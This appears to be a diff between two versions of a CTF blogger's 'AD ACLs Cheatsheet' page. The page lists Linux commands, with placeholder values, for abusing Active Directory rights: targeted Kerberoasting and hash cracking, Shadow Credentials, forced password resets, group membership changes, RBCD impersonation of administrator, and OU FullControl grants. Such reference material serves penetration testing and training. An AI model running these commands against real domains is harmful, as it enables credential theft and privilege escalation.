@@ -1,24 +1,24 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>AD ACLs Cheatsheet · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
   <link rel="icon" href="/img/cat-icon.png">
   <link rel="alternate" type="application/atom+xml" title="serioton" href="/atom.xml">
   
-  <meta name="description" content="Commands for abusing common AD ACLs from linux">
+  <meta name="description" content="Commands for abusing common AD ACLs from Linux">
 <meta property="og:type" content="article">
 <meta property="og:title" content="AD ACLs Cheatsheet">
 <meta property="og:url" content="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/">
 <meta property="og:site_name" content="serioton">
-<meta property="og:description" content="Commands for abusing common AD ACLs from linux">
+<meta property="og:description" content="Commands for abusing common AD ACLs from Linux">
 <meta property="og:locale" content="en_US">
 <meta property="og:image" content="https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet-flat.png">
 <meta property="article:published_time" content="2024-11-19T18:47:00.000Z">
@@ -34,33 +34,28 @@
 <meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet-flat.png">
   
 
-<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"AD ACLs Cheatsheet","description":"Commands for abusing common AD ACLs from linux","url":"https://seriotonctf.github.io/AD-ACLs-Cheatsheet/","mainEntityOfPage":"https://seriotonctf.github.io/AD-ACLs-Cheatsheet/","datePublished":"2024-11-19T18:47:00.000Z","dateModified":"2026-06-23T23:17:21.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet-flat.svg","keywords":"active directory, acl abuse, shadow credentials, targeted kerberoasting, rbcd, dcsync"}</script>
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"AD ACLs Cheatsheet","description":"Commands for abusing common AD ACLs from Linux","url":"https://seriotonctf.github.io/AD-ACLs-Cheatsheet/","mainEntityOfPage":"https://seriotonctf.github.io/AD-ACLs-Cheatsheet/","datePublished":"2024-11-19T18:47:00.000Z","dateModified":"2026-06-23T23:17:21.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/ad-acls-cheatsheet-flat.svg","keywords":"active directory, acl abuse, shadow credentials, targeted kerberoasting, rbcd, dcsync"}</script>
 
   <script>
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -69,45 +64,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -115,10 +90,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -133,142 +106,120 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 324">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#0b7f62;--cat-d:#5fd9b0" href="/categories/cheatsheet/">cheatsheet</a>
-        </nav>
-      
-      <h1 class="post-title">AD ACLs Cheatsheet</h1>
-      
-      
+    <h1>AD ACLs Cheatsheet</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
   <li><time datetime="2024-11-19T18:47:00.000Z">Nov 19, 2024</time></li>
-  <li class="meta-updated">Updated <time datetime="2026-06-23T23:17:21.000Z">Jun 23, 2026</time></li>
-  <li>3 min read</li>
-  <li class="meta-words">657 words</li>
+  <li>Updated <time datetime="2026-06-23T23:17:21.000Z">Jun 23, 2026</time></li>
+  <li>1 min read</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>Rights over other objects in Active Directory and how to abuse them from Linux. The sections are named after the BloodHound edges, and every command runs as the user who has the right.</p>
-<h2 id="GenericWrite-on-User"><a href="#GenericWrite-on-User" class="headerlink" title="GenericWrite on User"></a>GenericWrite on User</h2><blockquote>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <h2 id="GenericWrite-on-User"><a href="#GenericWrite-on-User" class="headerlink" title="GenericWrite on User"></a>GenericWrite on User</h2><blockquote>
 <p>Update object’s attributes</p>
 </blockquote>
-<h3 id="Targeted-Kerberoasting"><a href="#Targeted-Kerberoasting" class="headerlink" title="Targeted Kerberoasting"></a>Targeted Kerberoasting</h3><p>Adds an SPN to the user, requests a service ticket encrypted with their password hash, then removes the SPN.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">targetedKerberoast.py -d domain --dc-ip ip -u username -p password --dc-host dc --request-user target_user</span><br></pre></td></tr></table></div></figure>
-<p>Crack the hash with hashcat. Mode 13100 is for RC4 tickets, the ones that start with <code class="nb">$krb5tgs$23$</code>.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">hashcat -m 13100 -a 0 &lt;hash_file&gt; rockyou.txt --force</span><br></pre></td></tr></table></div></figure>
+<h3 id="Targeted-Kerberoasting"><a href="#Targeted-Kerberoasting" class="headerlink" title="Targeted Kerberoasting"></a>Targeted Kerberoasting</h3><figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>targetedKerberoast.py -d domain --dc-ip ip -u username -p password --dc-host dc --request-user target_user</pre></div></figure>
+<p>Crack the hash</p>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>hashcat -m 13100 -a 0 &lt;hash_file&gt; rockyou.txt --force</pre></div></figure>
 <p>Or with john</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">john &lt;hash_file&gt; --wordlist=rockyou.txt</span><br></pre></td></tr></table></div></figure>
-<h3 id="ShadowCredentials"><a href="#ShadowCredentials" class="headerlink" title="ShadowCredentials"></a>ShadowCredentials</h3><p>Adds a key to the <code>msDS-KeyCredentialLink</code> attribute of the target, uses it to get a TGT and the NT hash, then restores the attribute. The password does not change. It needs a DC with Windows Server 2016 or later that supports PKINIT.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">certipy shadow auto -u username@domain -p password -account target_user -dc-ip ip</span><br></pre></td></tr></table></div></figure>
-<p>Using Kerberos, with the ticket in <code class="nb">KRB5CCNAME</code></p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">certipy shadow auto -username username@domain -k -account target_user -dc-ip ip</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>john &lt;hash_file&gt; --wordlist=rockyou.txt</pre></div></figure>
+<h3 id="ShadowCredentials"><a href="#ShadowCredentials" class="headerlink" title="ShadowCredentials"></a>ShadowCredentials</h3><p>Needs a DC that supports PKINIT.</p>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>certipy shadow auto -u username@domain -p password -account target_user -dc-ip ip</pre></div></figure>
+<p>With Kerberos</p>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>certipy shadow auto -username username@domain -k -account target_user -dc-ip ip</pre></div></figure>
 <h2 id="GenericALL"><a href="#GenericALL" class="headerlink" title="GenericALL"></a>GenericALL</h2><blockquote>
 <p>Full rights to the object (add users to a group or reset user’s password)</p>
 </blockquote>
-<h3 id="Change-Password"><a href="#Change-Password" class="headerlink" title="Change Password"></a>Change Password</h3><p>Resets the password of a user without knowing the old one. The user can no longer log in with their old password, so use Shadow Credentials if you want to avoid that.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD --host dc -d domain -u username -p password set password target new_password</span><br></pre></td></tr></table></div></figure>
+<h3 id="Change-Password"><a href="#Change-Password" class="headerlink" title="Change Password"></a>Change Password</h3><figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>bloodyAD --host dc -d domain -u username -p password set password target new_password</pre></div></figure>
 <p>With <code class="nb">net</code> and an NT hash</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc password &#x27;username&#x27; &#x27;new_password&#x27; -U &#x27;domain&#x27;/&#x27;username&#x27;%&#x27;hash&#x27; -S &#x27;dc&#x27; --pw-nt-hash</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>net rpc password &#x27;username&#x27; &#x27;new_password&#x27; -U &#x27;domain&#x27;/&#x27;username&#x27;%&#x27;hash&#x27; -S &#x27;dc&#x27; --pw-nt-hash</pre></div></figure>
 <p>With <code class="nb">net</code> and a password</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc password &#x27;username&#x27; &#x27;new_password&#x27; -U &#x27;domain&#x27;/&#x27;username&#x27;%&#x27;password&#x27; -S &#x27;dc&#x27;</span><br></pre></td></tr></table></div></figure>
-<h3 id="Add-user-to-a-group"><a href="#Add-user-to-a-group" class="headerlink" title="Add user to a group"></a>Add user to a group</h3><p>When the target is a group. <code class="nb">net</code> asks for the password.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc group addmem target_group username -U domain/username -S dc</span><br></pre></td></tr></table></div></figure>
-<p>With bloodyAD. Request a new ticket or log in again after this, the old session does not have the new group.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD --host dc -d domain -u username -p password add groupMember target_group target_username</span><br></pre></td></tr></table></div></figure>
-<h3 id="RBCD"><a href="#RBCD" class="headerlink" title="RBCD"></a>RBCD</h3><p>When the target is a computer. This allows a computer account we control to impersonate users on the target. The full steps are in <a href="/RBCD-Notes/">RBCD Notes</a>.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">rbcd.py -delegate-from machine_name -delegate-to target -dc-ip ip -action write &#x27;domain/username:password&#x27;</span><br></pre></td></tr></table></div></figure>
-<p>Request a service ticket to the target as the administrator</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">getST.py -spn &#x27;cifs/dc&#x27; -impersonate administrator -dc-ip ip &#x27;domain/machine_name:password&#x27;</span><br></pre></td></tr></table></div></figure>
-<p>Load the ticket, then use it with <code class="nb">-k -no-pass</code> in Impacket or <code class="nb">--use-kcache</code> in NetExec</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">export KRB5CCNAME=administrator.ccache</span><br></pre></td></tr></table></div></figure>
-<h3 id="GenericALL-on-OU"><a href="#GenericALL-on-OU" class="headerlink" title="GenericALL on OU"></a>GenericALL on OU</h3><p>Gives us full control over the OU. With <code class="nb">-inheritance</code> it also applies to the users, groups and computers inside it, except the protected ones (<code class="nb">adminCount=1</code>).</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">dacledit.py -action &#x27;write&#x27; -rights &#x27;FullControl&#x27; -inheritance -principal username -target-dn &#x27;OU_DN&#x27; domain/username:password</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>net rpc password &#x27;username&#x27; &#x27;new_password&#x27; -U &#x27;domain&#x27;/&#x27;username&#x27;%&#x27;password&#x27; -S &#x27;dc&#x27;</pre></div></figure>
+<h3 id="Add-user-to-a-group"><a href="#Add-user-to-a-group" class="headerlink" title="Add user to a group"></a>Add user to a group</h3><p>With <code class="nb">net</code></p>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>net rpc group addmem target_group username -U domain/username -S dc</pre></div></figure>
+<p>With bloodyAD</p>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>bloodyAD --host dc -d domain -u username -p password add groupMember target_group target_username</pre></div></figure>
+<h3 id="RBCD"><a href="#RBCD" class="headerlink" title="RBCD"></a>RBCD</h3><figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>rbcd.py -delegate-from machine_name -delegate-to target -dc-ip ip -action write &#x27;domain/username:password&#x27;</pre></div></figure>
+<p>The full steps are in <a href="/RBCD-Notes/">RBCD Notes</a>. Request a ticket</p>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>getST.py -spn &#x27;cifs/dc&#x27; -impersonate administrator -dc-ip ip &#x27;domain/machine_name:password&#x27;</pre></div></figure>
+<p>Then load it</p>
